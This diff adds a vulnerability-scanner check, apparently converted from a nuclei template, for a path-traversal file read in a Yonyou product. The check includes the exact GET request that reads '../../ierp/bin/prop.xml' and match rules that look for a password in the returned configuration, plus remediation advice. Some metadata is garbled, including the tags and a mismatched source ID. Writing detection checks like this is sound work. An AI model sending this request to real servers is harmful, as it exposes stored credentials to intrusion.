@@ -1,0 +1,74 @@
+Id:
+VulnIde: 'vuln-Tss-4211'
+Name: 'yongyou-CDGServer3-fileread'
+CVEId: ''
+PrivilegeVuln: 0
+Enabled: true
+Level: high
+RequestConfigs:
+  - Method: GET
+    Url: '/hrss/ELTextFile.load.d?src=../../ierp/bin/prop.xml'
+    Headers: |-
+      User-Agent: Mozilla/5.0 (Windows NT 10.0; Win64; x64) AppleWebKit/537.36 (KHTML, like Gecko) Chrome/120.0.0.0 Safari/537.36
+      X-Requested-With: XMLHttpRequest
+      Accept-Encoding: gzip, deflate, br
+      Accept-Language: zh-CN,zh;q=0.9b
+    Remark: 'nuclei 语料原始请求（已归一化）'
+MatchRules:
+  - MatchType: status
+    ResponseIndex: -1
+    Target: status
+    Condition: contains_any
+    Content: |-
+      200
+  - MatchType: text
+    ResponseIndex: -1
+    Target: body
+    Condition: contains_all
+    Content: |-
+      <enableHotDeploy>
+      password
+TestDepth: single-domain
+Verification: unverified
+Confidence: 75
+Author: TestSecScan
+CweId: 'CWE-22'
+CvssScore: '8.6'
+CvssVector: ""
+AffectedProducts: '语料未标注具体版本（见 References 原链接）'
+Description: |-
+  【语料描述】yongyou-CDGServer3-fileread
+  
+  【复现要点】附件为 nuclei 格式 POC（xsssql/aid-2810），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：a,u,t,o
+  
+  【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+  【语料来源】xsssql（xsssql/aid-2810）
+Solution: |-
+  对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+AddTime: 2026-11-14T00:00:00+08:00
+References: |-
+  语料原文站内链接 https://poc.xsssql.com/index.php?aid=102810
+PocType: yaml
+PocNum: 1
+Hash: ""
+DefaultLanguage: cn
+Languages:
+  cn:
+    Name: yongyou-CDGServer3-fileread
+    Description: |
+      【语料描述】yongyou-CDGServer3-fileread
+      
+      【复现要点】附件为 nuclei 格式 POC（xsssql/aid-2810），请求与匹配规则由 nuclei 模板归一化转换：请求序列 1 步，匹配规则 2 条。标签：a,u,t,o
+      
+      【判定依据】nuclei matchers 转换，命中条件见 MatchRules。
+      【语料来源】xsssql（xsssql/aid-2810）
+    Solution: |
+      对文件路径做规范化与白名单校验，禁止 .. 穿越与绝对路径读取；限制 Web 服务账户文件系统权限。
+    AffectedProducts: 语料未标注具体版本（见 References 原链接）
+  en:
+    Name: yongyou-CDGServer3-fileread
+    Description: |
+      [Corpus] yongyou-CDGServer3-fileread (xsssql aid-2810). Converted from a nuclei-format POC attached to the article; 1 normalized request step(s) and 2 matcher rule(s). Tags: a,u,t,o.
+    Solution: |
+      Canonicalize and allowlist file paths, forbid traversal sequences and absolute reads; restrict web service account filesystem permissions.
+    AffectedProducts: ""
